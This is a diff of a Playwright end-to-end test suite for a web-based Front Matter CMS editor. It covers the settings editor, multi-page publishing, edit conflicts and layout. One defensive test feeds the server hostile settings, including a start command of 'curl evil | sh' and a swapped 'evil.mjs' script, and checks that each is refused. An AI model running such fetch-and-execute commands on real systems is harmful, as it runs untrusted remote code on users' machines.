@@ -11,7 +11,7 @@ import { join } from 'node:path';
 import { chromium } from 'playwright-core';
 import { createGitHub, serve } from './fake-github.mjs';
 import { startApp } from '../../scripts/app.mjs';
-import { files } from './site.mjs';
+import { files, newSite } from './site.mjs';
 
 const OUT = new URL('./output/', import.meta.url).pathname;
 mkdirSync(OUT, { recursive: true });
@@ -258,10 +258,266 @@ const scenarios = {
     assert.match(csp, /default-src 'none'.*sandbox/);
   },
 
-  async 'a repository without a configuration explains itself'(t) {
-    await t.page.locator('.crumb').click();
-    await t.page.getByRole('button', { name: /no-config/ }).click();
-    await t.page.getByText('There is no frontmatter.json in this repository').waitFor();
+  async 'settings: a new Astro site is set up from its collections'(t) {
+    const { page, github } = t;
+    const repo = github.others['new-site'];
+    await page.locator('.crumb').click();
+    await page.getByRole('button', { name: /new-site/ }).click();
+    await page.getByRole('heading', { name: 'Set up new-site' }).waitFor();
+    await page.getByText('Astro was found in this repository').waitFor();
+    const folder = page.getByRole('checkbox', { name: /Guides/ });
+    assert.equal(await folder.isChecked(), true);
+    await page.getByText('Not possible in a form: ratings').waitFor();
+    assert.equal(await page.getByRole('checkbox', { name: /Notes/ }).isChecked(), false);
+    assert.equal(await page.getByLabel('Folder with images').inputValue(), 'src/assets');
+    await page.screenshot({ path: `${OUT}setup.png`, fullPage: true });
+    // A folder that does not exist yet can be added, and typed with a slash at the end.
+    await page.getByLabel('Another folder').pressSequentially('src/content/recipes/');
+    await page.getByRole('button', { name: 'Add', exact: true }).click();
+    await page.getByRole('checkbox', { name: /Recipes/ }).uncheck();
+    await page.getByRole('button', { name: 'Save frontmatter.json to main' }).click();
+    await page.getByRole('heading', { name: 'Content' }).waitFor();
+    assert.equal(await page.locator('.pages li').count(), 2);
+    const [commit] = repo.history();
+    assert.deepEqual([commit.message, commit.files], ['Set up Front Matter', ['frontmatter.json']]);
+    const made = JSON.parse(repo.read('frontmatter.json'));
+    assert.deepEqual(made['frontMatter.content.pageFolders'], [{ title: 'Guides', path: '[[workspace]]/src/content/guides', contentTypes: ['guides'] }]);
+    assert.deepEqual(made['frontMatter.content.publicFolder'], { path: '[[workspace]]/src/assets', relative: true });
+    assert.deepEqual(made['frontMatter.taxonomy.contentTypes'][0].fields.map((f) => [f.name, f.type]), [['title', 'string'], ['summary', 'string'], ['pubDate', 'datetime'], ['cover', 'image'], ['level', 'choice'], ['tags', 'tags']]);
+    // And the form works, with the image from src/assets.
+    await page.getByRole('button', { name: /Your first loaf/ }).click();
+    await page.getByLabel('Level').selectOption('Hard');
+    assert.match(await page.locator('.images img').getAttribute('src'), /^\/api\/asset/);
+    await save(t);
+    await saved(t);
+    assert.deepEqual(lines(newSite['src/content/guides/first.md'], repo.read('src/content/guides/first.md')), { gone: ['level: Easy'], added: ['level: Hard'] });
+  },
+
+  async 'settings: change a content type, and the rest of the file stays'(t) {
+    const { page, github } = t;
+    await tab(t, 'Settings');
+    await page.getByRole('region', { name: 'post' }).waitFor();
+    const saveButton = page.getByRole('button', { name: 'Save…' });
+    assert.equal(await saveButton.isDisabled(), true);
+    // The preview shows the form as it is now.
+    const preview = page.getByRole('complementary', { name: 'Example of the form' });
+    await preview.getByLabel('Description *').waitFor();
+    await page.getByRole('button', { name: 'Add a field' }).last().click();
+    await page.getByText('has a field without a name').waitFor();
+    assert.equal(await saveButton.isDisabled(), true);
+    await page.locator('.field-form').getByLabel('Title', { exact: true }).pressSequentially('Oven temperature');
+    assert.equal(await page.getByLabel('Name in the page').inputValue(), 'ovenTemperature');
+    await page.getByLabel('Type', { exact: true }).selectOption('number');
+    await page.getByLabel('Highest').fill('300');
+    await page.getByLabel('Show only when').selectOption('kind');
+    assert.equal(await page.getByLabel('Value', { exact: true }).inputValue(), 'Recipe');
+    // Only there when the kind is Recipe.
+    assert.equal(await preview.getByLabel('Oven temperature').count(), 0);
+    await preview.getByLabel('Kind').selectOption('Recipe');
+    await preview.getByLabel('Oven temperature').waitFor();
+    await page.screenshot({ path: `${OUT}settings-types.png`, fullPage: true });
+    // A new choice for a field that is there.
+    await page.getByRole('button', { name: /Kind kind/ }).click();
+    await page.getByRole('button', { name: 'Add a choice' }).click();
+    await page.getByLabel('Choice 3', { exact: true }).fill('News');
+    await page.getByRole('button', { name: 'Move Description up' }).click();
+    // Looking elsewhere does not lose anything.
+    await tab(t, 'Media');
+    await tab(t, 'Settings');
+    await saveButton.click();
+    await page.getByRole('dialog').getByText('"News"').waitFor();
+    await page.waitForTimeout(200);
+    await page.screenshot({ path: `${OUT}settings-save.png` });
+    await page.getByRole('button', { name: 'Save to main' }).click();
+    await page.getByRole('status').filter({ hasText: 'Saved to main' }).waitFor();
+    const text = String(github.read('frontmatter.json'));
+    assert.match(text, /\/\/ Shared with the VS Code extension/);
+    const { gone, added } = lines(files['frontmatter.json'], text);
+    assert.deepEqual(gone, ['        { "title": "Kind", "name": "kind", "type": "choice", "choices": ["Recipe", "Story"] },']);
+    assert.deepEqual(added.slice(0, 1), ['        { "title": "Kind", "name": "kind", "type": "choice", "choices": ["Recipe", "Story", "News"] },']);
+    assert.ok(added.length < 20, `${added.length} lines`);
+    assert.deepEqual(github.history()[0].files, ['frontmatter.json']);
+    // The site uses it right away.
+    await tab(t, 'Content');
+    await openLoaf(t);
+    await page.getByRole('spinbutton', { name: 'Oven temperature' }).fill('240');
+    await save(t);
+    await saved(t);
+    assert.match(String(github.read(LOAF)), /^ovenTemperature: 240$/m);
+  },
+
+  async 'settings: suggestions, renaming and deleting content types'(t) {
+    const { page, github } = t;
+    github.push('content/pages/about.md', '---\ntitle: About\nrating: 5\nphoto: /images/loaf.svg\n---\n\nHello.');
+    github.push('content/journal/typed.md', '---\ntitle: Typed\nfmContentType: post\n---\n\nHello.');
+    await page.reload();
+    await tab(t, 'Settings');
+    await page.getByRole('list', { name: 'Content types' }).getByRole('button', { name: 'post' }).waitFor();
+    await page.getByRole('button', { name: 'Add', exact: true }).click();
+    await page.getByRole('button', { name: /Start empty/ }).click();
+    await page.getByText('A content type has no name').waitFor();
+    await page.getByLabel('Name', { exact: true }).fill('page');
+    await page.getByRole('button', { name: 'Folders' }).click();
+    await page.getByRole('list', { name: 'Folders' }).getByRole('button', { name: 'Pages' }).click();
+    await page.getByRole('checkbox', { name: 'page' }).check();
+    // Fields its pages have, that the form has not.
+    await page.getByRole('button', { name: 'Content types' }).click();
+    await page.getByRole('list', { name: 'Content types' }).getByRole('button', { name: 'page' }).click();
+    const missing = page.getByRole('group', { name: 'Also used in these pages' });
+    await missing.getByRole('button', { name: 'Rating' }).click();
+    await missing.getByRole('button', { name: 'Photo' }).click();
+    // Renaming follows in the folder; a page that has the name in it is pointed out.
+    await page.getByRole('list', { name: 'Content types' }).getByRole('button', { name: 'post' }).click();
+    await page.getByLabel('Name', { exact: true }).fill('story');
+    await page.getByText('One page has “post” written in it').waitFor();
+    await page.getByRole('button', { name: 'Save…' }).click();
+    await page.getByRole('button', { name: 'Save to main' }).click();
+    await page.getByRole('status').filter({ hasText: 'Saved to main' }).waitFor();
+    let text = String(github.read('frontmatter.json'));
+    assert.match(text, /"title": "Journal".*"contentTypes": \["story"\]/);
+    assert.match(text, /"photo"/);
+    await page.getByRole('button', { name: 'Delete…' }).click();
+    await page.getByRole('dialog').getByText('3 pages use it').waitFor();
+    await page.getByRole('dialog').getByText('It is also taken off Journal').waitFor();
+    await page.getByRole('button', { name: 'Delete', exact: true }).click();
+    assert.equal(await page.getByRole('list', { name: 'Content types' }).getByRole('button').count(), 1);
+    await page.getByRole('button', { name: 'Save…' }).click();
+    await page.getByRole('button', { name: 'Save to main' }).click();
+    await page.getByRole('dialog').waitFor({ state: 'detached' });
+    text = String(github.read('frontmatter.json'));
+    assert.doesNotMatch(text, /story/);
+    assert.match(text, /\/\/ Shared with the VS Code extension/);
+  },
+
+  async 'settings: folders, snippets and general'(t) {
+    const { page, github } = t;
+    github.push('content/recipes/rye.md', '---\ntitle: Rye bread\nhours: 12\n---\n\nSlow.');
+    await page.reload();
+    await tab(t, 'Settings');
+    await page.getByRole('button', { name: 'Folders' }).click();
+    // Found, with a content type from its pages.
+    await page.getByRole('group', { name: 'Folders with pages' }).getByRole('button', { name: /content\/recipes/ }).click();
+    const folder = page.getByRole('region', { name: 'Recipes' });
+    assert.equal(await folder.getByRole('checkbox', { name: 'recipes' }).isChecked(), true);
+    await folder.getByLabel('Title').fill('Our recipes');
+    await page.getByLabel('File names start with').selectOption('none');
+    await page.screenshot({ path: `${OUT}settings-folders.png`, fullPage: true });
+    await page.getByRole('button', { name: 'Snippets' }).last().click();
+    await page.getByRole('button', { name: 'Add', exact: true }).click();
+    await page.getByLabel('Name', { exact: true }).fill('Tip');
+    await page.getByText('There already is a snippet with this name').waitFor();
+    await page.getByLabel('Name', { exact: true }).fill('Quote');
+    await page.getByLabel('Text', { exact: true }).fill('> [[&selection]]\n>\n> [[who');
+    await page.getByText('has a placeholder that is not closed').waitFor();
+    await page.getByLabel('Text', { exact: true }).fill('> [[&selection]]\n>\n> [[who]]');
+    await page.getByText('who: asked for as a line of text').waitFor();
+    await page.screenshot({ path: `${OUT}settings-snippets.png`, fullPage: true });
+    await page.getByRole('button', { name: 'General' }).click();
+    await page.getByLabel('Address of the site').fill('https://bakery.example');
+    await page.getByRole('switch', { name: 'Fill in the date of the last change' }).uncheck();
+    await page.getByLabel('Length of a title').fill('50');
+    await page.screenshot({ path: `${OUT}settings-general.png`, fullPage: true });
+    await page.getByRole('button', { name: 'Save…' }).click();
+    await page.getByLabel('What changed').fill('Add recipes');
+    await page.getByRole('button', { name: 'Save to main' }).click();
+    await page.getByRole('status').filter({ hasText: 'Saved to main' }).waitFor();
+    assert.equal(github.history()[0].message, 'Add recipes');
+    const text = String(github.read('frontmatter.json'));
+    for (const part of [/"title": "Our recipes"/, /"filePrefix": ""/, /"Quote"/, /"frontMatter\.website\.host": "https:\/\/bakery\.example"/, /"frontMatter\.taxonomy\.seoTitleLength": 50/, /"name": "hours"/]) {
+      assert.match(text, part);
+    }
+    assert.match(text, /"frontMatter\.content\.autoUpdateDate": false,\n/);
+    await tab(t, /^Snippets/);
+    await page.getByRole('button', { name: /Quote/ }).waitFor();
+    await tab(t, /^Content/);
+    await page.getByRole('button', { name: /Rye bread/ }).click();
+    await page.getByRole('spinbutton', { name: 'Hours' }).waitFor();
+  },
+
+  async 'settings: from other files are shown, and Front Matter’s own form can be taken over'(t) {
+    const { page, github } = t;
+    github.push('config/shared.json', '{ "frontMatter.taxonomy.contentTypes": [{ "name": "shared", "fields": [{ "name": "title", "type": "string" }] }], "frontMatter.content.pageFolders": [{ "title": "Shared folder", "path": "[[workspace]]/content/journal" }] }');
+    github.push('frontmatter.json', '{\n  "frontMatter.extends": ["./config/shared.json"]\n}\n');
+    await page.reload();
+    await tab(t, 'Settings');
+    await page.getByText('This content type is in another settings file').waitFor();
+    assert.equal(await page.getByRole('button', { name: 'Delete…' }).count(), 0);
+    await page.getByRole('button', { name: 'Folders' }).click();
+    await page.getByRole('main').getByText('Shared folder').waitFor();
+    // Nothing anywhere: the built-in form.
+    github.push('frontmatter.json', '{\n  // Nothing yet\n}\n');
+    await page.reload();
+    await page.getByRole('button', { name: 'Make it your own' }).click();
+    await page.getByRole('button', { name: 'Delete Categories' }).click();
+    await page.getByRole('button', { name: 'Folders' }).click();
+    await page.getByRole('group', { name: 'Folders with pages' }).getByRole('button', { name: /content\/journal/ }).click();
+    await page.getByRole('button', { name: 'Save…' }).click();
+    await page.getByRole('button', { name: 'Save to main' }).click();
+    await page.getByRole('status').filter({ hasText: 'Saved to main' }).waitFor();
+    const text = String(github.read('frontmatter.json'));
+    assert.match(text, /\/\/ Nothing yet/);
+    assert.doesNotMatch(text, /categories/);
+    assert.match(text, /"path": "\[\[workspace\]\]\/content\/journal"/);
+    await tab(t, /^Content/);
+    assert.equal(await page.locator('.pages li').count(), 3);
+  },
+
+  async 'settings: on a phone and in the dark'(t) {
+    const { page } = t;
+    await tab(t, 'Settings');
+    await page.getByRole('button', { name: /Kind kind/ }).click();
+    await page.setViewportSize({ width: 390, height: 844 });
+    await page.emulateMedia({ colorScheme: 'dark' });
+    const wide = () => page.evaluate(() => document.documentElement.scrollWidth - document.documentElement.clientWidth);
+    for (const name of ['Content types', 'Folders', 'Snippets', 'General']) {
+      await page.getByRole('group', { name: 'Part of the settings' }).getByRole('button', { name }).click();
+      if (name === 'Content types') {
+        await page.screenshot({ path: `${OUT}settings-phone.png`, fullPage: true });
+      }
+      assert.equal(await wide(), 0, `${name} is wider than the screen`);
+    }
+  },
+
+  async 'settings: someone else was first'(t) {
+    const { page, github } = t;
+    await tab(t, 'Settings');
+    await page.getByLabel('Name', { exact: true }).fill('story');
+    github.push('frontmatter.json', files['frontmatter.json'].replace('"Journal"', '"Diary"'));
+    await page.getByRole('button', { name: 'Save…' }).click();
+    await page.getByRole('button', { name: 'Save to main' }).click();
+    await page.getByText('Someone else changed the settings').waitFor();
+    assert.match(String(github.read('frontmatter.json')), /"Diary"/);
+    page.once('dialog', (d) => void d.accept());
+    await page.getByRole('button', { name: 'Load them again' }).click();
+    await page.getByText('Used for Diary').waitFor();
+    assert.equal(await page.getByLabel('Name', { exact: true }).inputValue(), 'post');
+  },
+
+  async 'settings: the server refuses commands and other files'(t) {
+    const { page, github } = t;
+    const before = github.history().length;
+    const text = files['frontmatter.json'];
+    const send = (body) => page.evaluate(async (b) => {
+      const { sha } = await (await fetch('/api/settings?owner=demo&repo=my-site')).json();
+      const res = await fetch('/api/settings', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ owner: 'demo', repo: 'my-site', branch: 'main', path: 'frontmatter.json', baseSha: sha, ...b }) });
+      return [res.status, (await res.json()).error];
+    }, body);
+    assert.deepEqual(await send({ text: text.replace('./scripts/count.mjs', './scripts/evil.mjs') }), [400, '“frontMatter.custom.scripts” can not be changed from here.']);
+    assert.deepEqual(await send({ text: text.replace('npm run dev', 'curl evil | sh') }), [400, 'This start command can not be set from here.']);
+    assert.deepEqual(await send({ text: text.replace('"name": "post",', '"name": "post", "postScript": "x",') }), [400, 'Scripts can not be added from here.']);
+    assert.deepEqual(await send({ text: '{', }), [400, 'These settings are not valid JSON.']);
+    assert.equal((await send({ path: 'package.json', text: '{}' }))[0], 400);
+    assert.equal((await send({ path: 'content/frontmatter.json', baseSha: null, text: '{}' }))[0], 400);
+    // Nor does calling the settings a data file.
+    github.push('frontmatter.json', text.replace('"frontMatter.data.files": [', '"frontMatter.data.files": [{ "id": "own", "file": "[[workspace]]/frontmatter.json", "fileType": "json" },'));
+    assert.deepEqual(await page.evaluate(async () => {
+      const { sha } = await (await fetch('/api/settings?owner=demo&repo=my-site')).json();
+      const res = await fetch('/api/commit', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ owner: 'demo', repo: 'my-site', branch: 'main', files: [{ path: 'frontmatter.json', baseSha: sha, content: '{}' }] }) });
+      return [res.status, (await res.json()).error];
+    }), [400, '“frontmatter.json” can not be saved from here.']);
+    // Saying there is no file yet does not get around the comparison.
+    assert.equal((await send({ baseSha: null, text: '{}' }))[0] >= 400, true);
+    assert.equal(github.history().length, before + 1);
   },
 
   async 'settings split over local files are combined'(t) {
@@ -443,7 +699,7 @@ const scenarios = {
     await page.getByRole('dialog').getByRole('button', { name: 'Close' }).click();
     await page.getByRole('button', { name: 'All content' }).click();
     await tab(t, 'Site');
-    await page.getByRole('button', { name: 'Settings' }).click();
+    await page.getByRole('button', { name: 'Start settings' }).click();
     await page.getByLabel('Start command').fill('node nothing-here.mjs');
     await page.getByRole('button', { name: 'Save', exact: true }).click();
     await page.getByRole('button', { name: 'Get the latest' }).click();
@@ -455,7 +711,7 @@ const scenarios = {
     const { page, github } = t;
     github.push('scripts/count.mjs', "console.log('key=' + process.env.OVEN_KEY + ' github=' + Object.entries(process.env).some(([k, v]) => /ghu_|not-a-secret/.test(k + v)));\n");
     await tab(t, 'Site');
-    await page.getByRole('button', { name: 'Settings' }).click();
+    await page.getByRole('button', { name: 'Start settings' }).click();
     await page.getByLabel('Variables').fill('# comment\nOVEN_KEY="very hot"');
     await page.getByRole('button', { name: 'Save', exact: true }).click();
     await page.getByRole('dialog').waitFor({ state: 'detached' });
@@ -643,6 +899,162 @@ const scenarios = {
     await page.getByRole('button', { name: 'Copy as snippet' }).click();
     await page.getByRole('button', { name: 'Copy', exact: true }).click();
     assert.equal(await page.evaluate(() => navigator.clipboard.readText()), '<video src="/videos/oven.mp4" title="" controls></video>');
+  },
+
+  async 'publish several: two pages in one commit, from the header'(t) {
+    const { page, github } = t;
+    const button = page.getByRole('banner').getByRole('button', { name: /^Publish \d/ });
+    assert.equal(await button.count(), 0);
+    await openLoaf(t);
+    await page.getByLabel('Title *').fill('Loaf two');
+    // The open page has its own button, so one is enough.
+    assert.equal(await button.isVisible(), false);
+    await page.getByRole('button', { name: 'All content' }).click();
+    assert.equal(await button.textContent(), ' Publish 1 change');
+    await page.getByRole('button', { name: /Keeping a starter/ }).click();
+    await append(t, ' Really.');
+    await paste(t, ['jar.png']);
+    await page.getByRole('button', { name: 'Plain image' }).click();
+    await page.getByRole('button', { name: 'Insert', exact: true }).click();
+    assert.equal(await button.textContent(), ' Publish 2 changes');
+    await page.getByRole('button', { name: 'All content' }).click();
+    await tab(t, 'Media');
+    await button.click();
+    const dialog = page.getByRole('dialog', { name: 'Publish changes' });
+    assert.equal(await dialog.getByLabel('Describe the change').inputValue(), 'Update “Loaf two” and “Keeping a starter alive”');
+    await page.waitForTimeout(200);
+    await page.screenshot({ path: `${OUT}publish-several.png` });
+    await dialog.getByRole('button', { name: 'Publish 2 pages' }).click();
+    await page.getByRole('status').filter({ hasText: 'Published 2 pages to main.' }).waitFor();
+    const history = github.history();
+    assert.equal(history.length, 2);
+    assert.deepEqual(history[0].files.sort(), [LOAF, 'content/journal/keeping-a-starter.md', 'public/images/jar.png']);
+    // Like publishing one: the date of the last change is filled in.
+    assert.deepEqual(lines(files[LOAF], github.read(LOAF)), { gone: ['title: "Our country loaf, step by step"', 'lastmod: 2026-11-18'], added: ['title: "Loaf two"', `lastmod: ${today()}`] });
+    assert.equal(await button.count(), 0);
+    await tab(t, /^Content/);
+    assert.equal(await page.getByText('Unsaved', { exact: true }).count(), 0);
+    await page.getByRole('button', { name: /Loaf two/ }).click();
+    assert.equal(await page.getByRole('button', { name: 'Publish…' }).isDisabled(), true);
+  },
+
+  async 'publish several: someone else was first, all or nothing'(t) {
+    const { page, github } = t;
+    const STARTER = 'content/journal/keeping-a-starter.md';
+    const button = page.getByRole('banner').getByRole('button', { name: /^Publish \d/ });
+    await openLoaf(t);
+    await page.getByLabel('Title *').fill('Mine');
+    await page.getByRole('button', { name: 'All content' }).click();
+    await page.getByRole('button', { name: /Keeping a starter/ }).click();
+    await page.getByLabel('Title *').fill('Starter care');
+    github.push(LOAF, files[LOAF].replace('Our country loaf, step by step', 'Theirs'));
+    github.push(STARTER, files[STARTER].replace('a little patience', 'a lot of patience'));
+    await button.click();
+    const dialog = page.getByRole('dialog', { name: 'Publish changes' });
+    await dialog.getByRole('button', { name: 'Publish 2 pages' }).click();
+    await dialog.getByText('Someone else also changed “Title”').waitFor();
+    assert.equal(github.history().length, 3, 'nothing is published');
+    await page.screenshot({ path: `${OUT}publish-clash.png` });
+    // The other page can go on its own, with their change in it.
+    await dialog.getByRole('button', { name: 'Publish 1 page' }).click();
+    await page.getByRole('dialog').waitFor({ state: 'detached' });
+    assert.deepEqual(github.history()[0].files, [STARTER]);
+    assert.match(String(github.read(STARTER)), /title: Starter care\ndescription: Flour, water and a lot of patience/);
+    assert.match(String(github.read(LOAF)), /Theirs/);
+    // The page that is open shows what was combined.
+    assert.match(await page.getByLabel('Description *').inputValue(), /a lot of patience/);
+    await button.click();
+    await dialog.getByRole('button', { name: 'Publish 1 page' }).click();
+    await dialog.getByRole('button', { name: 'Open the page' }).click();
+    await page.getByRole('button', { name: 'Publish…' }).waitFor();
+    assert.equal(await page.getByLabel('Title *').inputValue(), 'Mine');
+  },
+
+  async 'publish several: saved drafts are listed, not chosen'(t) {
+    const { page, github } = t;
+    await openLoaf(t);
+    await page.getByLabel('Title *').fill('From a draft');
+    await saveDraft(t);
+    await page.getByRole('button', { name: 'All content' }).click();
+    await page.getByRole('button', { name: 'New page' }).click();
+    await page.getByLabel('Title', { exact: true }).fill('Winter menu');
+    await page.getByRole('dialog').getByRole('button', { name: 'Create' }).click();
+    await append(t, 'Soup.');
+    await saveDraft(t);
+    await page.getByRole('button', { name: 'All content' }).click();
+    await page.reload();
+    await page.getByRole('banner').getByRole('button', { name: 'Publish 2 changes' }).click();
+    const dialog = page.getByRole('dialog', { name: 'Publish changes' });
+    assert.equal(await dialog.getByRole('button', { name: 'Publish 0 pages' }).isDisabled(), true);
+    await dialog.getByRole('checkbox', { name: /Winter menu/ }).check();
+    assert.equal(await dialog.getByLabel('Describe the change').inputValue(), 'Add “Winter menu”');
+    await dialog.getByText('Still empty, but required: Description').waitFor();
+    await dialog.getByRole('checkbox', { name: /From a draft/ }).check();
+    await dialog.getByRole('button', { name: 'Publish 2 pages' }).click();
+    await page.getByRole('status').filter({ hasText: 'Published 2 pages' }).waitFor();
+    assert.deepEqual(github.history()[0].files.sort(), [LOAF, 'content/journal/winter-menu.md']);
+    assert.match(String(github.read('content/journal/winter-menu.md')), /Soup\./);
+    assert.deepEqual(github.drafts(), []);
+    assert.equal(await page.getByText('Unpublished changes', { exact: true }).count(), 0);
+  },
+
+  async 'publish several: over two repositories, a conflict in one stops both'(t) {
+    const { page, github } = t;
+    const content = github.others['bakery-content'];
+    github.push('.gitmodules', '[submodule "shared"]\n\tpath = shared\n\turl = https://github.com/demo/bakery-content.git\n');
+    github.addSubmodule('shared', content.head());
+    github.push('frontmatter.json', '{ "frontMatter.content.pageFolders": [{ "title": "News", "path": "[[workspace]]/shared/posts" }, { "title": "Journal", "path": "[[workspace]]/content/journal" }] }');
+    await page.reload();
+    await page.getByRole('button', { name: /A second oven/ }).click();
+    await append(t, ' At last.');
+    await page.getByRole('button', { name: 'All content' }).click();
+    await page.getByRole('button', { name: /Keeping a starter/ }).click();
+    await append(t, ' Yes.');
+    const before = [github.history().length, content.history().length];
+    github.push('content/journal/keeping-a-starter.md', files['content/journal/keeping-a-starter.md'].replace('five weeks', 'six weeks'));
+    const button = page.getByRole('banner').getByRole('button', { name: 'Publish 2 changes' });
+    const dialog = page.getByRole('dialog', { name: 'Publish changes' });
+    await button.click();
+    await dialog.getByRole('button', { name: 'Publish 2 pages' }).click();
+    await dialog.getByText('Someone else also changed the text').waitFor();
+    assert.deepEqual([github.history().length, content.history().length], [before[0] + 1, before[1]]);
+    await dialog.getByRole('button', { name: 'Publish 1 page' }).click();
+    await dialog.waitFor({ state: 'detached' });
+    assert.match(String(content.read('posts/oven.md')), /May\. At last\./);
+    assert.equal(github.pointer('shared'), content.head());
+  },
+
+  async 'the header stays at the top'(t) {
+    const { page } = t;
+    const box = async (selector) => page.locator(selector).evaluate((e) => { const { top, bottom } = e.getBoundingClientRect(); return [Math.round(top), Math.round(bottom)]; });
+    const scroll = async () => {
+      await page.evaluate(() => scrollTo(0, 400));
+      await page.waitForFunction(() => scrollY > 100);
+    };
+    await page.setViewportSize({ width: 1360, height: 500 });
+    await scroll();
+    assert.equal((await box('.header'))[0], 0);
+    await page.evaluate(() => scrollTo(0, 0));
+    await openLoaf(t);
+    await scroll();
+    const [top, bottom] = await box('.header');
+    assert.equal(top, 0);
+    // The title and buttons of the page come right below it.
+    assert.equal((await box('.editor-head'))[0], bottom);
+    await page.setViewportSize({ width: 1360, height: 860 });
+    await page.evaluate(() => scrollTo(0, 150));
+    await page.screenshot({ path: `${OUT}header.png` });
+    // On a phone only the header stays, with the button to publish in it.
+    await page.setViewportSize({ width: 390, height: 844 });
+    await page.getByLabel('Title *').fill('Small');
+    await scroll();
+    assert.equal((await box('.header'))[0], 0);
+    await page.screenshot({ path: `${OUT}header-phone.png` });
+    assert.equal(await page.evaluate(() => document.documentElement.scrollWidth - innerWidth) <= 0, true);
+    await page.getByRole('banner').getByRole('button', { name: 'Publish 1 change' }).click();
+    await page.getByRole('dialog', { name: 'Publish changes' }).getByRole('button', { name: 'Publish 1 page' }).click();
+    await page.getByRole('dialog').waitFor({ state: 'detached' });
+    assert.match(String(t.github.read(LOAF)), /title: "?Small/);
   },
 
   async 'draft: save, go on after a reload, publish'(t) {
@@ -952,7 +1364,7 @@ const scenarios = {
 
 const wanted = process.argv[2] ?? '';
 const chosen = Object.entries(scenarios).filter(([name]) => wanted.split('|').some((w) => name.includes(w)));
-const accounts = chosen.map((_, i) => createGitHub({ files, id: `s${i}`, others: { 'bakery-content': { 'posts/oven.md': '---\ntitle: A second oven\ndate: 2026-03-01\n---\n\nIt arrives in May.' } } }));
+const accounts = chosen.map((_, i) => createGitHub({ files, id: `s${i}`, others: { 'new-site': newSite, 'bakery-content': { 'posts/oven.md': '---\ntitle: A second oven\ndate: 2026-03-01\n---\n\nIt arrives in May.' } } }));
 const started = Date.now();
 const github = await serve(accounts);
 // E2E_DEV=1 uses the dev server: no build, and readable errors.
